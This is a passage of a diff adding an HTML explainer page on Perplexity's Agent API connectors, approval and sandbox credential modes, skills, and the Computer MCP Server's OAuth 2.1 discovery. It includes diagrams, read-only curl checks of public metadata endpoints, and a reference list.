+    <text x="280" y="128" fill="#e6eef7" font-size="10.4">• Custom remote MCP: HTTP or SSE</text>
+    <text x="280" y="145" fill="#e6eef7" font-size="10.4">• Vault stores token; app sends ID only</text>
+    <text x="280" y="162" fill="#ff7a1a" font-size="10.4" font-weight="600">• Deferred discovery ON by default</text>
+    <text x="280" y="180" fill="#4fb3e8" font-size="10.2">• Selected managed creds bridge Sandbox</text>
+
+    <!-- Col 3: Per-request MCP -->
+    <rect x="532" y="36" width="248" height="174" rx="11" fill="#e3f3fc" stroke="#10223a" stroke-width="1.5"/>
+    <text x="546" y="58" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13">3. Per-request Remote MCP</text>
+    <text x="546" y="76" fill="#10223a" font-size="10.5" font-weight="600">type: "mcp" (Request-scoped)</text>
+    <text x="546" y="96" fill="#10223a" font-size="10.4">• App passes server_url &amp; authorization</text>
+    <text x="554" y="110" fill="#10223a" font-size="10.4">on every single Agent API request</text>
+    <text x="546" y="128" fill="#10223a" font-size="10.4">• Transport: Streamable HTTP only</text>
+    <text x="546" y="145" fill="#10223a" font-size="10.4">• Eager loading by default (opt in via</text>
+    <text x="554" y="159" fill="#10223a" font-size="10.4">defer_loading: true per server)</text>
+    <text x="546" y="180" fill="#10223a" font-size="10.2" font-weight="600">• Never bridges creds into Sandbox</text>
+
+    <!-- Bottom fork: GitHub connector + Sandbox switch -->
+    <rect x="0" y="226" width="780" height="140" rx="12" fill="#10223a"/>
+    <text x="16" y="249" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="13.5">Critical nuance: how connector_github switches between Sandbox CLI mode and MCP approval mode</text>
+
+    <rect x="16" y="262" width="364" height="90" rx="8" fill="#4fb3e8"/>
+    <text x="28" y="281" fill="#10223a" font-weight="700" font-size="11.2">Path A: Sandbox CLI bridge (default with sandbox)</text>
+    <text x="28" y="299" fill="#10223a" font-size="10.1">• sandbox on + NO allowed_tools + approval "never"/null</text>
+    <text x="28" y="316" fill="#10223a" font-size="10.1">• git &amp; gh inherit GitHub auth directly inside container</text>
+    <text x="28" y="333" fill="#10223a" font-size="10.1" font-weight="600">• Emits sandbox_results (no mcp_call or approvals)</text>
+
+    <rect x="398" y="262" width="366" height="90" rx="8" fill="#ff7a1a"/>
+    <text x="410" y="281" fill="#10223a" font-weight="700" font-size="11.2">Path B: Guarded MCP tool mode (approvals / allowlist)</text>
+    <text x="410" y="299" fill="#10223a" font-size="10.1">• ANY allowed_tools OR require_approval != "never"</text>
+    <text x="410" y="316" fill="#10223a" font-size="10.1">• Sandbox gets NO GitHub creds (git/gh unauthenticated)</text>
+    <text x="410" y="333" fill="#10223a" font-size="10.1" font-weight="600">• Calls pause for mcp_approval_request via mcp_call</text>
+   </g>
+  </svg>
+  <figcaption class="cap">Sources: Computer MCP Server <a class="ref" href="#ref-1">[1]</a>, Agent API Connectors <a class="ref" href="#ref-19">[19]</a>, and Agent API MCP <a class="ref" href="#ref-20">[20]</a>. Tool approvals cannot intercept individual bash commands inside the sandbox, so enabling any approval policy intentionally cuts off the sandbox credential bridge.</figcaption>
+ </figure>
+
+ <h3>Three context &amp; reliability mechanics every builder needs to know</h3>
+ <ul>
+  <li><b>Deferred tool discovery (<code>tool_search_output</code>):</b> Enterprise connectors expose dozens of tools whose JSON schemas can quickly crowd out a prompt. Project Connectors turn on <b>deferred loading by default</b> (and per-request MCP enables it via <code>defer_loading: true</code>): Perplexity still runs initial discovery and records the full catalog in <code>mcp_list_tools</code>, but the model initially sees only the namespace and searches it on demand—emitting <code>tool_search_output</code> before making an <code>mcp_call</code> <a class="ref" href="#ref-19">[19]</a> <a class="ref" href="#ref-20">[20]</a>. Because catalog search spends a turn, always raise <code>max_steps</code> on direct-model calls or the run may stop right after searching <a class="ref" href="#ref-19">[19]</a> <a class="ref" href="#ref-20">[20]</a>.</li>
+  <li><b>Silent in-band connector errors:</b> When a connector token expires or is revoked, the tool call returns an <code>mcp_call</code> item with <code>"error": "AUTH_REQUIRED"</code> (other values: <code>INVALID_ARGUMENTS</code>, <code>POLICY_DENIED</code>, <code>CONNECTOR_UNAVAILABLE</code>, <code>CONNECTOR_INTERNAL_ERROR</code>, <code>TOOL_ERROR</code>)—and the overall Agent API request <b>still returns HTTP 200 and finishes answering without the connector</b> <a class="ref" href="#ref-19">[19]</a>. Worse, a disconnected connector emits <code>"tools": []</code> with no error at all. Production harnesses must inspect both <code>mcp_call.error</code> and empty <code>mcp_list_tools</code> arrays <a class="ref" href="#ref-19">[19]</a>.</li>
+  <li><b>Progressive-disclosure Skills (<code>SKILL.md</code>):</b> Following the open Agent Skills specification, an Agent API request can attach up to <b>16 skills</b> across three kinds: built-in skills (<code>office</code> or individual <code>office/{pdf,docx,pptx,xlsx}</code> leaves), one-off inline skills (up to 65,536 bytes, no files), or Project-scoped custom ZIP bundles (up to 32 MiB compressed and decompressed, 100 files max, 500 skills per Project, immutable revisions updated with optimistic concurrency <code>expected_revision</code> returning HTTP <code>409</code> on conflict) <a class="ref" href="#ref-21">[21]</a>. Initially the model pays tokens only for each skill's <code>name</code> and <code>description</code>; calling <code>load_skill</code> loads the instructions and mounts the bundle's scripts and reference docs inside the sandbox under <code>/home/user/workspace/skills/&lt;skill-name&gt;/</code> <a class="ref" href="#ref-21">[21]</a>.</li>
+ </ul>
+
+ <figure class="diag">
+  <div class="bar"><b>Runtime sequence: deferred discovery, MCP approval pause, and progressive skill mount</b><button class="btn" data-copy="m3">Copy Mermaid</button></div>
+  <div class="mm"><pre class="mermaid" id="m3">sequenceDiagram
+  autonumber
+  participant App as Your App / Harness
+  participant API as Perplexity Agent API
+  participant LLM as Selected Model
+  participant MCP as Connector / Remote MCP
+  participant SBX as Linux Sandbox
+
+  App->>API: POST /v1/agent (connector + require_approval + skills[] + sandbox)
+  API->>MCP: Discover tool catalog (recorded in mcp_list_tools)
+  API->>LLM: Prompt + connector namespace + skill names/descriptions ONLY
+  LLM->>API: Search deferred catalog (queries: ["search", "issue"])
+  API-->>LLM: tool_search_output (only matched tool schemas enter context)
+  LLM->>API: Propose mcp_call(args)
+  API-->>App: Pause! Response contains mcp_approval_request (id: mcpr_...)
+  Note over App: App inspects server_label, name and args in backend (never trust browser)
+  App->>API: POST /v1/agent (previous_response_id + mcp_approval_response + SAME tools[])
+  Note over App,API: ZDR orgs replay user msg + mcp_approval_request + response in input[]
+  API->>MCP: Execute approved tool call
+  MCP-->>API: Tool output
+  API->>LLM: Return mcp_call result
+  LLM->>API: Call load_skill("fact-check")
+  API->>SBX: Mount bundle at /home/user/workspace/skills/fact-check/
+  API-->>LLM: Return SKILL.md body (skill_loaded item)
+  LLM->>SBX: Read references &amp; run bundled validator script
+  SBX-->>LLM: stdout + exit_code 0
+  LLM-->>App: Final verified message (and share_file download IDs)</pre></div>
+  <figcaption class="cap">Sources: Agent API Connectors <a class="ref" href="#ref-19">[19]</a>, MCP <a class="ref" href="#ref-20">[20]</a>, and Skills <a class="ref" href="#ref-21">[21]</a>. Two approval details that trip teams up: you must resend the exact <code>tools</code> array on the approval follow-up (the API does not cache tool definitions across turns), and an empty filter <code>{"never": {"tool_names": []}}</code> matches <em>every</em> tool and disables approvals <a class="ref" href="#ref-20">[20]</a>.</figcaption>
+ </figure>
+</div></section>
+
+<section class="band alt" id="mcp-bridge-governance"><div class="wrap">
+ <h2>Calling Computer over MCP, OAuth 2.1, and enterprise governance</h2>
+ <p>Perplexity publishes <b>two separate MCP servers</b> that serve completely different jobs: the <b>Perplexity API MCP Server</b> wraps Search and Sonar APIs with an API key, while the <b>Perplexity Computer MCP Server</b> (<code>https://www.perplexity.ai/rest/computer/mcp</code>) exposes the full cloud agent—Linux VM, cloud browser, 400+ connectors, Projects, and asset storage—to external harnesses like Claude Code, Codex, Gemini CLI, VS Code, Windsurf, and Claude Desktop <a class="ref" href="#ref-1">[1]</a>.</p>
+ <p>Rather than accepting static bearer API keys (which it explicitly rejects), the Computer MCP Server implements the full <b>OAuth 2.1 + RFC 9728 Protected Resource Metadata + RFC 8414 Authorization Server Discovery + Dynamic Client Registration</b> stack with mandatory <code>S256</code> PKCE, public-client auth (<code>token_endpoint_auth_methods_supported: ["none"]</code>), scope <code>asi:query</code>, and loopback/allowlisted redirect URI enforcement <a class="ref" href="#ref-1">[1]</a> <a class="ref" href="#ref-25">[25]</a>.</p>
+
+ <figure class="diag">
+  <div class="bar"><b>OAuth 2.1 discovery &amp; MCP Task delegation handshake (verified live)</b><button class="btn" data-copy="m4">Copy Mermaid</button></div>
+  <div class="mm"><pre class="mermaid" id="m4">sequenceDiagram
+  autonumber
+  participant Client as MCP Client (e.g. Claude Code / VS Code)
+  participant Res as /rest/computer/mcp
+  participant Well as /.well-known/ OAuth Metadata
+  participant Auth as OAuth 2.1 Endpoints + Browser
+
+  Client->>Res: Initial unauthenticated request (Streamable HTTP)
+  Res-->>Client: HTTP 401 + WWW-Authenticate Bearer scope="asi:query" + resource_metadata URL
+  Client->>Well: GET /.well-known/oauth-protected-resource/rest/computer/mcp
+  Well-->>Client: resource + authorization_servers + scopes_supported: ["asi:query"]
+  Client->>Well: GET /.well-known/oauth-authorization-server/rest/computer/mcp
+  Well-->>Client: authorize, token &amp; register URLs · S256 PKCE · iss param supported
+  Client->>Auth: POST /rest/computer/mcp/register (DCR; redirect_uri localhost/allowlist)
+  Auth-->>Client: Registered client_id
+  Client->>Auth: Open browser → /authorize (code_challenge_method=S256, scope=asi:query)
+  Auth-->>Client: Redirect with authorization code + iss parameter (RFC 9207)
+  Client->>Auth: POST /token (code + PKCE code_verifier)
+  Auth-->>Client: Access token + refresh token (Perplexity API keys rejected here)
+  Client->>Res: POST /rest/computer/mcp (Bearer token + io.modelcontextprotocol/tasks)
+  Res-->>Client: taskId + _meta["ai.perplexity/threadId"] + stopUrl</pre></div>
+  <figcaption class="cap">Sources: Perplexity Computer MCP Server documentation <a class="ref" href="#ref-1">[1]</a> and our live probes of <code>/rest/computer/mcp</code> and both <code>.well-known</code> discovery documents on 6 December 2026 <a class="ref" href="#ref-25">[25]</a>.</figcaption>
+ </figure>
+
+ <h3>Privacy, Zero Data Retention (ZDR), and Enterprise Analytics</h3>
+ <div class="three">
+  <div class="card">
+   <span class="tag">Privacy &amp; ZDR</span>
+   <h3>No default ZDR</h3>
+   <p>Under Perplexity's API Terms of Service, Customer Content is <b>not used to train generative AI models by default</b>, and Perplexity holds SOC 2 Type II, a 2025 HIPAA Gap Assessment, and CAIQlite <a class="ref" href="#ref-23">[23]</a>. However, <b>Zero Data Retention is NOT enabled by default</b> (except on the Embeddings API): ZDR requires a written agreement and account configuration, disables <code>previous_response_id</code>, and blocks non-ZDR models (<code>claude-fable-*</code>, <code>openai/gpt-6.2-astra</code>, and <code>amazon/ergo-1.0</code> return HTTP <code>403</code>) <a class="ref" href="#ref-12">[12]</a> <a class="ref" href="#ref-20">[20]</a> <a class="ref" href="#ref-23">[23]</a>.</p>
+  </div>
+  <div class="card">
+   <span class="tag">Observability</span>
+   <h3>Free Analytics API</h3>
+   <p>Enterprise organizations can enable a free, org-scoped <b>Computer Analytics API</b> (one active key per org, separate from <code>PERPLEXITY_API_KEY</code>) to pull up to 90 days of complete UTC-bucketed time series across nine datasets: <code>credit_usage</code>, <code>query_volume</code>, <code>daily_active_users</code>, <code>connectors</code>, <code>artifacts</code>, <code>skills</code>, <code>spaces</code>, <code>workflows</code>, and <code>task_durations</code>—plus <code>/v2</code> per-member credit and query breakdowns <a class="ref" href="#ref-24">[24]</a>.</p>
+  </div>
+  <div class="card">
+   <span class="tag">Compliance</span>
+   <h3>Seat pools &amp; watermarking</h3>
+   <p>Org members drawing from a shared enterprise credit pool report <code>seat</code> usage (<code>used</code>, <code>total</code>, <code>pool_used</code>, <code>pool_cap</code>, <code>pool_depleted</code>) via <code>usage_get</code> <a class="ref" href="#ref-1">[1]</a>. Across the API platform, models generally apply machine-readable watermarking or Content Credentials under Article 50 of the EU AI Act (with documented model exceptions such as <code>amazon/ergo-1.0</code>) <a class="ref" href="#ref-12">[12]</a> <a class="ref" href="#ref-23">[23]</a>.</p>
+  </div>
+ </div>
+</div></section>
+
+<section class="band" id="live-checks"><div class="wrap">
+ <h2>What we verified live—and what stayed docs-only</h2>
+ <p>Because we did not have a paid Perplexity Computer session or API key on the writing machine, we limited live testing to unauthenticated production endpoints that any developer can inspect safely with <code>curl</code>, and documented every unverified runtime boundary explicitly <a class="ref" href="#ref-25">[25]</a>.</p>
+
+ <figure class="svgbox">
+  <svg viewBox="0 0 780 314" role="img" aria-label="Verification results card showing three live HTTP probes executed against perplexity.ai on 6 December 2026. Check 1: GET https://www.perplexity.ai/rest/computer/mcp returned HTTP/2 401 with exact WWW-Authenticate header Bearer scope=&quot;asi:query&quot;, resource_metadata=&quot;https://www.perplexity.ai/.well-known/oauth-protected-resource/rest/computer/mcp&quot;. Check 2: GET /.well-known/oauth-protected-resource/rest/computer/mcp returned HTTP/2 200 JSON confirming resource, authorization_servers, scopes_supported [&quot;asi:query&quot;], and bearer_methods_supported [&quot;header&quot;]. Check 3: GET /.well-known/oauth-authorization-server/rest/computer/mcp returned HTTP/2 200 JSON confirming authorize, token, and register endpoints, grant_types authorization_code and refresh_token, token_endpoint_auth_methods_supported [&quot;none&quot;], code_challenge_methods_supported [&quot;S256&quot;], and authorization_response_iss_parameter_supported true.">
+   <g font-family="Inter" font-size="10.8">
+    <text x="0" y="20" fill="currentColor" font-family="Outfit" font-weight="700" font-size="16.5">Live HTTP probes against Perplexity Computer MCP discovery (6 December 2026)</text>
+
+    <!-- Probe 1 -->
+    <rect x="0" y="36" width="780" height="82" rx="11" fill="#10223a"/>
+    <rect x="14" y="48" width="84" height="24" rx="6" fill="#ff7a1a"/>
+    <text x="56" y="64" fill="#10223a" text-anchor="middle" font-weight="700" font-size="10.8">HTTP/2 401</text>
+    <text x="110" y="64" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="12.5">1. Unauthenticated MCP endpoint challenge (GET /rest/computer/mcp)</text>
+    <text x="14" y="90" fill="#4fb3e8" font-family="JetBrains Mono,monospace" font-size="9.5">www-authenticate: Bearer scope="asi:query",</text>
+    <text x="14" y="106" fill="#e6eef7" font-family="JetBrains Mono,monospace" font-size="9.5">  resource_metadata="https://www.perplexity.ai/.well-known/oauth-protected-resource/rest/computer/mcp"</text>
+
+    <!-- Probe 2 -->
+    <rect x="0" y="128" width="780" height="82" rx="11" fill="#e3f3fc" stroke="#10223a" stroke-width="1.5"/>
+    <rect x="14" y="140" width="84" height="24" rx="6" fill="#4fb3e8"/>
+    <text x="56" y="156" fill="#10223a" text-anchor="middle" font-weight="700" font-size="10.8">HTTP/2 200</text>
+    <text x="110" y="156" fill="#10223a" font-family="Outfit" font-weight="700" font-size="12.5">2. RFC 9728 Protected Resource Metadata</text>
+    <text x="14" y="182" fill="#10223a" font-family="JetBrains Mono,monospace" font-size="9.5">resource: "https://www.perplexity.ai/rest/computer/mcp" · authorization_servers: [".../rest/computer/mcp"]</text>
+    <text x="14" y="198" fill="#10223a" font-family="JetBrains Mono,monospace" font-size="9.5">scopes_supported: ["asi:query"] · bearer_methods_supported: ["header"]</text>
+
+    <!-- Probe 3 -->
+    <rect x="0" y="220" width="780" height="84" rx="11" fill="#10223a"/>
+    <rect x="14" y="232" width="84" height="24" rx="6" fill="#4fb3e8"/>
+    <text x="56" y="248" fill="#10223a" text-anchor="middle" font-weight="700" font-size="10.8">HTTP/2 200</text>
+    <text x="110" y="248" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="12.5">3. RFC 8414 Authorization Server Metadata</text>
+    <text x="14" y="274" fill="#e6eef7" font-family="JetBrains Mono,monospace" font-size="9.4">endpoints: /authorize · /token · /register (DCR) · grant_types: authorization_code, refresh_token</text>
+    <text x="14" y="290" fill="#4fb3e8" font-family="JetBrains Mono,monospace" font-size="9.4">token_endpoint_auth_methods: ["none"] · code_challenge_methods: ["S256"] · iss_parameter_supported: true</text>
+   </g>
+  </svg>
+  <figcaption class="cap">Source: our live <code>curl</code> checks on 6 December 2026 <a class="ref" href="#ref-25">[25]</a>. Everything matched the published Computer MCP Server OAuth 2.1 specification verbatim <a class="ref" href="#ref-1">[1]</a>.</figcaption>
+ </figure>
+
+ <table class="cmp">
+  <thead><tr><th>Area</th><th>Evidence basis</th><th>What remains to test live</th></tr></thead>
+  <tbody>
+   <tr><td><b>Computer MCP OAuth 2.1 discovery</b></td><td data-h="Evidence basis">Verified live via <code>curl</code> against <code>perplexity.ai</code> on 6 December 2026 <a class="ref" href="#ref-25">[25]</a></td><td data-h="What remains to test live">Interactive browser PKCE flow, Dynamic Client Registration, and authenticated <code>call_perplexity_computer</code> / <code>models_list</code> / MCP Tasks polling</td></tr>
+   <tr><td><b>Perplexity Computer web runtime &amp; connectors</b></td><td data-h="Evidence basis">Official Computer MCP Server &amp; Analytics API docs <a class="ref" href="#ref-1">[1]</a> <a class="ref" href="#ref-24">[24]</a></td><td data-h="What remains to test live">End-to-end credit consumption per mode, live Project Brain retrieval behavior, cloud browser login flows, and published website URL lifetime</td></tr>
+   <tr><td><b>Agent &amp; Orchestrator APIs</b></td><td data-h="Evidence basis">Official <code>docs.perplexity.ai</code> Markdown docs <a class="ref" href="#ref-11">[11]</a>–<a class="ref" href="#ref-23">[23]</a></td><td data-h="What remains to test live">Live <code>perplexity/auto</code> routing headers, Code Mode 10s <code>cell_id</code> handoff, <code>connector_github</code> + <code>sandbox</code> credential bridge switch, and ZDR <code>403</code> enforcement</td></tr>
+   <tr><td><b>SPACE Firecracker platform</b></td><td data-h="Evidence basis">Open-source <code>perplexityai/SPACE</code> repository docs <a class="ref" href="#ref-3">[3]</a>–<a class="ref" href="#ref-10">[10]</a></td><td data-h="What remains to test live">Local Kind cluster deployment on a Linux host with KVM, warm-pool claim latency vs. cold boot, and <code>NetworkPolicyV1</code> TLS exemption enforcement</td></tr>
+  </tbody>
+ </table>
+
+ <h3>Reproduce the live OAuth 2.1 discovery checks</h3>
+ <p>These three read-only commands require no Perplexity account or API key and inspect the live Computer MCP gateway metadata directly <a class="ref" href="#ref-25">[25]</a>:</p>
+ <div class="sh"><pre><span class="c"># 1. Confirm the 401 WWW-Authenticate header and resource_metadata pointer</span>
+curl -sS -D - -o /dev/null https://www.perplexity.ai/rest/computer/mcp
+
+<span class="c"># 2. Inspect RFC 9728 Protected Resource Metadata</span>
+curl -sSL https://www.perplexity.ai/.well-known/oauth-protected-resource/rest/computer/mcp | jq
+
+<span class="c"># 3. Inspect RFC 8414 Authorization Server Metadata (PKCE S256, DCR, RFC 9207 iss)</span>
+curl -sSL https://www.perplexity.ai/.well-known/oauth-authorization-server/rest/computer/mcp | jq</pre><button>Copy</button></div>
+</div></section>
+
+<section class="band alt" id="learn-more"><div class="wrap">
+ <h2>Learn more</h2>
+ <ul class="links">
+  <li><a href="https://docs.perplexity.ai/docs/getting-started/integrations/computer-mcp-server">Perplexity Computer MCP Server</a><span>Official reference for OAuth 2.1 setup, MCP Tasks, threads, Projects, incognito mode, presigned S3 uploads, and interactive checkpoints.</span></li>
+  <li><a href="https://github.com/perplexityai/SPACE">perplexityai/SPACE on GitHub</a><span>Open-source Rust/Apache-2.0 Firecracker microVM sandbox platform, including architecture, warm pools, base snapshots, and egress policies.</span></li>
+  <li><a href="https://docs.perplexity.ai/docs/orchestrator/routing-and-reliability">Orchestrator API: Routing &amp; Reliability</a><span>Two-level routing with <code>perplexity/auto</code>, automatic reasoning effort, cache affinity, and cross-deployment failover.</span></li>
+  <li><a href="https://docs.perplexity.ai/docs/agent-api/effort">Agent API: Effort Levels</a><span>Complete published specs for <code>fast</code>, <code>low</code>, <code>medium</code>, <code>high</code>, <code>xhigh</code>, and <code>ultra</code> presets, pinning, and frozen configs.</span></li>
+  <li><a href="https://docs.perplexity.ai/docs/agent-api/tools/code-mode">Agent API: Code Mode</a><span>How <code>programmatic_tool_calling</code> lets models orchestrate parallel tool calls inside a sandboxed JavaScript program.</span></li>
+  <li><a href="https://docs.perplexity.ai/docs/agent-api/tools/connectors">Agent API: Connectors</a><span>Managed and custom remote MCP connectors, deferred tool discovery, the GitHub Sandbox bridge, and in-band error codes.</span></li>
+  <li><a href="../what-an-agent-harness-does/">What an agent harness does</a><span>Foundational guide to the agent loop, tools, permissions, sandboxing, and context management.</span></li>
+  <li><a href="../how-google-antigravity-works/">How Google Antigravity works</a><span>Compare Perplexity's cloud Firecracker model with Antigravity's local OS-native terminal sandbox across desktop, CLI, IDE, and SDK.</span></li>
+ </ul>
+</div></section>
+
+<section class="band" id="references"><div class="wrap">
+ <h2>References</h2>
+ <ol class="refs">
+  <li id="ref-1">Perplexity Documentation, "Perplexity Computer MCP Server": Computer capabilities (cloud browser with login-gated/JS rendering and parallel batching, interactive Linux VM with Python/Node.js/ffmpeg, 400+ OAuth connectors, document/media creation, live website publishing), OAuth 2.1 + <code>S256</code> PKCE + DCR (scope <code>asi:query</code>, API keys rejected, localhost/allowlist redirect URIs), <code>call_perplexity_computer</code>, <code>models_list</code> modes (<code>light</code>/<code>standard</code>/<code>high</code>/<code>ultra</code>) and efforts (<code>none</code>..<code>max</code>), threads, Projects &amp; Project Brain (<code>reader</code>/<code>writer</code>/<code>editor</code>/<code>owner</code>), incognito 24-hour expiry and no-fallback guarantee, presigned S3 file uploads (200 MB paid / 25 MB Free), durable versioned assets (<code>root_asset_id</code>, <code>parent_asset_id</code>, 1h download URLs, 24h site previews), 2-minute checkpoint wait vs. MCP Tasks (<code>io.modelcontextprotocol/tasks</code>, <code>pollIntervalMs: 5000</code>, <code>ttlMs: 30d</code>, <code>tasks/cancel</code> caveat), <code>usage_get</code> personal credits vs. org seat/shared pool, and interactive checkpoint events. Read 6 December 2026. https://docs.perplexity.ai/docs/getting-started/integrations/computer-mcp-server</li>
+  <li id="ref-2">Perplexity Documentation, "Overview": seven Perplexity APIs sharing one API key and <code>api.perplexity.ai</code> host (Search, Context, Agent, Decisions, Orchestrator at <code>/orchestrator/v1</code>, Embeddings, and Monitor). Read 6 December 2026. https://docs.perplexity.ai/docs/getting-started/overview</li>
+  <li id="ref-3">Perplexity Open-Source Repository, "SPACE (Sandboxed Platform for Agentic Code Execution)": Apache-2.0 Rust platform running code in isolated Firecracker microVMs over HTTP and SSE, OpenAPI specs (<code>/openapi-m1.json</code>, <code>/openapi.json</code>, <code>/openapi-full.json</code>), and layered crate structure. Read 6 December 2026. https://github.com/perplexityai/SPACE</li>
+  <li id="ref-4">SPACE Documentation, "Architecture": separation of template, sandbox, process, command session, and operation lifetimes; PostgreSQL desired state, cluster controller, Kubernetes vs. Direct adapters, containerd runtime shim, worker services (<code>space-sbxmgr-svc</code>, <code>space-volmgr-svc</code> with btrfs copy-on-write, <code>space-tmplmgr-svc</code>, <code>space-credmgr-svc</code>, <code>space-netgtw-svc</code>, <code>spaced-svc</code> guest agent), separate Data Plane with non-interchangeable attachment tokens and optional API-authorized Native <code>files:*</code>, four lifecycle states (Running, Paused [resident RAM, non-durable], Suspended [VM memory + state + rootfs snapshot, 6-hour idle default], Deleted), file durability at lifecycle boundaries, inline-durable execution, and DNS-bound <code>tls_interception_exemptions</code>. Read 6 December 2026. https://github.com/perplexityai/SPACE/blob/main/docs/architecture.md</li>
+  <li id="ref-5">SPACE Documentation, "Warm pools": Kubernetes warm pools (<code>kubernetes_pool_configs</code>), rolling <code>warm_pool_policies</code>, content-hashed template releases (<code>sha256:...</code>), admission-time slot claiming, and cold-boot triggers (release/size mismatch, custom <code>disk_mib</code>, file-change tracking). Read 6 December 2026. https://github.com/perplexityai/SPACE/blob/main/docs/warm-pools.md</li>
+  <li id="ref-6">SPACE Documentation, "Base snapshots": single-node base snapshots (<code>space-tmplmgr base-snapshot</code>), node warm pools, and <code>--boot-mode</code> fallback chain (<code>pool</code> → <code>base-snapshot</code> → <code>cold</code>). Read 6 December 2026. https://github.com/perplexityai/SPACE/blob/main/docs/base-snapshots.md</li>
+  <li id="ref-7">SPACE Documentation, "Your first sandbox": non-interchangeable management vs. attachment tokens, argument-array command execution, bounded live event stream (<code>Last-Event-ID</code>, <code>resync_required</code>, <code>output_truncated</code>), HTTP <code>409 sandbox_not_running</code> on suspended sandboxes, and Drain v2 automatic suspend + cross-node restore. Read 6 December 2026. https://github.com/perplexityai/SPACE/blob/main/docs/first-sandbox.md</li>
+  <li id="ref-8">SPACE Documentation, "E2B Compatibility Wrapper (ECW)": ECW lifecycle mapping (ECW <code>pause</code> = SPACE <code>suspend</code>, ECW <code>resume</code> = SPACE <code>restore</code>), <code>space.resources</code> admission bounds (1–32 vCPU, 512–65,536 MiB RAM, 1–131,072 MiB disk) forcing cold boot, client concurrency/live caps, and Drain v2 reconnect behavior. Read 6 December 2026. https://github.com/perplexityai/SPACE/blob/main/docs/ecw.md</li>
+  <li id="ref-9">SPACE Documentation, "Full network policies through ECW": <code>NetworkPolicyV1</code> full-replacement JSON policy, <code>tls_interception</code> and <code>tls_interception_exemptions</code>, and strict per-method credential header injection (<code>GET</code>, <code>POST</code>, <code>HEAD</code> where <code>GET</code> does not include <code>HEAD</code>). Read 6 December 2026. https://github.com/perplexityai/SPACE/blob/main/docs/ecw-network-policy.md</li>
+  <li id="ref-10">SPACE Documentation, "Operator egress profiles": <code>SPACE_EGRESS_PROFILES</code> startup configuration, exact domain/IP/CIDR selectors (no wildcards), federated create header <code>X-Space-Egress-Profiles: +sensor -audit</code>, immutable PostgreSQL <code>egress_profiles</code> selection, and explicit tenant/platform deny precedence. Read 6 December 2026. https://github.com/perplexityai/SPACE/blob/main/docs/egress-profiles.md</li>
+  <li id="ref-11">Perplexity Documentation, "Routing &amp; Reliability (Orchestrator API)": two-level routing (<code>perplexity/auto</code> model routing + automatic provider deployment routing), compatibility filtering (tier, ZDR, org settings, parameters), decision model reading descriptions only across 1–5 routes (media bypassing to <code>default_model</code>), <code>reasoning_effort: "auto"</code>, <code>x-perplexity-autoroute-*</code> response headers, <code>x-session-id</code> / <code>prompt_cache_key</code> cache affinity, and automatic deployment retry vs. non-retried HTTP 400. Read 6 December 2026. https://docs.perplexity.ai/docs/orchestrator/routing-and-reliability</li>
+  <li id="ref-12">Perplexity Documentation, "Orchestrator Models &amp; Pricing": multi-provider model catalog (Anthropic, OpenAI, Google, xAI, Z.AI, DeepSeek, Moonshot AI, Amazon), usage tiers (Tier 0, Tier 1 at $50 cumulative credit purchases, Tier 2 at $250; HTTP 402 error), ZDR model exclusions (<code>claude-fable-*</code>, <code>openai/gpt-6.2-astra</code>, <code>amazon/ergo-1.0</code> returning HTTP 403), and billing/service-tier rules. Read 6 December 2026. https://docs.perplexity.ai/docs/orchestrator/models</li>
+  <li id="ref-13">Perplexity Documentation, "Agent API Models": multi-provider Agent API catalog (Anthropic, OpenAI, Google, xAI, Z.AI, DeepSeek, Moonshot AI, NVIDIA, Perplexity), per-token pricing, and <code>flex</code> (0.5×) / <code>priority</code> (2×) service tiers. Read 6 December 2026. https://docs.perplexity.ai/docs/agent-api/models</li>
+  <li id="ref-14">Perplexity Documentation, "Effort (Agent API)": six effort levels (<code>fast</code>, <code>low</code>, <code>medium</code>, <code>high</code>, <code>xhigh</code>, <code>ultra</code>) separate from <code>reasoning.effort</code>, exact published models, step budgets (1, 5, 15, 40, 300), Code Mode and Sandbox activation at <code>high</code>/<code>xhigh</code>/<code>ultra</code>, <code>xhigh</code> 150,000-token context compaction and auto built-in skills, 128,000 per-generation output ceiling, dynamic vs. <code>name@version</code> pinned vs. frozen configurations, automatic <code>prompt_cache_key</code>, and per-tool override merge rules. Read 6 December 2026. https://docs.perplexity.ai/docs/agent-api/effort</li>
+  <li id="ref-15">Perplexity Documentation, "Profiles (Agent API)": reusable, organization-owned, versioned configuration bundles (<code>profile_...</code>) as the user-managed counterpart to Perplexity-managed effort levels, immutable versions, and per-request overrides. Read 6 December 2026. https://docs.perplexity.ai/docs/agent-api/profiles</li>
+  <li id="ref-16">Perplexity Documentation, "Model Fallback (Agent API)": cross-provider <code>models</code> fallback chain of up to 5 models tried in order, billed solely at the model that serves the request. Read 6 December 2026. https://docs.perplexity.ai/docs/agent-api/model-fallback</li>
+  <li id="ref-17">Perplexity Documentation, "Code Mode (Agent API)": <code>{"type": "programmatic_tool_calling"}</code> and <code>allowed_callers</code> (<code>direct</code> vs. <code>programmatic</code>), sandboxed JavaScript execution (<code>await tools.&lt;name&gt;</code>, <code>Promise.all</code>, <code>text()</code>, <code>ToolError</code>, no imports/<code>fetch</code>/<code>process</code>), tool-to-function bindings, 10-second <code>cell_id</code> running handoff, immutable <code>fingerprint</code> on replay, and pausing for custom functions (<code>caller</code>) or MCP approvals. Read 6 December 2026. https://docs.perplexity.ai/docs/agent-api/tools/code-mode</li>
+  <li id="ref-18">Perplexity Documentation, "Sandbox (Agent API)" and "Background Mode": isolated Linux container running Python and bash with shared state across calls within one response, internet access, preinstalled Perplexity SDK, ~1 MiB stdout/stderr truncation, <code>share_file</code> and <code>/v1/agent/{id}/files/{file_id}/content</code> downloads, and asynchronous <code>background: true</code> polling / <code>starting_after</code> SSE stream reconnection. Read 6 December 2026. https://docs.perplexity.ai/docs/agent-api/tools/sandbox</li>
